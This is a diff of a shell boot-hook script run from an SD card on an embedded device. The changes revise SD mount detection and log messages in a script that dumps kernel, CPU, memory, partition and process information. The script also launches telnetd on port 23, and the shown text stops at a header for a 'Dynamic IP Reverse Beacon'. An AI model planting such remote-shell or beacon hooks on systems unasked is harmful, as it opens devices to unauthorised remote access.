@@ -5,9 +5,11 @@
 # Author: MulattoTech / Dylan Mellor & Antigravity
 # ==============================================================================
 
-SD_PATH="/mnt/mmc01"
-if [ ! -d "$SD_PATH" ]; then
-    SD_PATH=$(df | grep -E 'sd|mmc' | awk '{print $NF}' | head -n1)
+# Automatically detect current SD card mount path
+SCRIPT_DIR=$(cd "$(dirname "$0")" && pwd)
+SD_PATH="${SCRIPT_DIR}"
+if [ ! -d "$SD_PATH" ] || [ "$SD_PATH" = "/" ]; then
+    SD_PATH=$(df 2>/dev/null | grep -E 'sd|mmc' | awk '{print $NF}' | head -n1)
 fi
 if [ -z "$SD_PATH" ]; then
     SD_PATH="/mnt/sdcard"
@@ -16,12 +18,13 @@ fi
 LOG_FILE="${SD_PATH}/boot_hook.log"
 DUMP_FILE="${SD_PATH}/hardware_dump.txt"
 
-echo "[$(date)] Monai Boot Hook Initializing..." >> "$LOG_FILE"
+echo "[$(date)] Monai Boot Hook Initializing on ${SD_PATH}..." > "$LOG_FILE"
 
 # 1. Hardware Profiling Dump (Non-Destructive)
 echo "=== SYSTEM & HARDWARE PROFILER ===" > "$DUMP_FILE"
 echo "Date: $(date)" >> "$DUMP_FILE"
 echo "Kernel: $(uname -a)" >> "$DUMP_FILE"
+echo "SD Mount Path: ${SD_PATH}" >> "$DUMP_FILE"
 echo "" >> "$DUMP_FILE"
 
 echo "--- /proc/cpuinfo ---" >> "$DUMP_FILE"
@@ -33,7 +36,7 @@ cat /proc/version >> "$DUMP_FILE" 2>/dev/null
 echo "" >> "$DUMP_FILE"
 
 echo "--- /proc/meminfo ---" >> "$DUMP_FILE"
-cat /proc/meminfo | head -n 10 >> "$DUMP_FILE" 2>/dev/null
+cat /proc/meminfo | head -n 12 >> "$DUMP_FILE" 2>/dev/null
 echo "" >> "$DUMP_FILE"
 
 echo "--- /proc/partitions ---" >> "$DUMP_FILE"
@@ -51,12 +54,12 @@ echo "" >> "$DUMP_FILE"
 echo "--- Running Processes ---" >> "$DUMP_FILE"
 ps >> "$DUMP_FILE" 2>/dev/null
 
-echo "[$(date)] Hardware dump written to ${DUMP_FILE}" >> "$LOG_FILE"
+echo "[$(date)] Hardware dump written successfully." >> "$LOG_FILE"
 
 # 2. Start Diagnostic Telnet Server (Port 23)
 if command -v telnetd >/dev/null 2>&1; then
     telnetd &
-    echo "[$(date)] telnetd started on port 23" >> "$LOG_FILE"
+    echo "[$(date)] telnetd spawned on port 23" >> "$LOG_FILE"
 fi
 
 # 3. Background Communication Bridge (Dynamic IP Reverse Beacon)
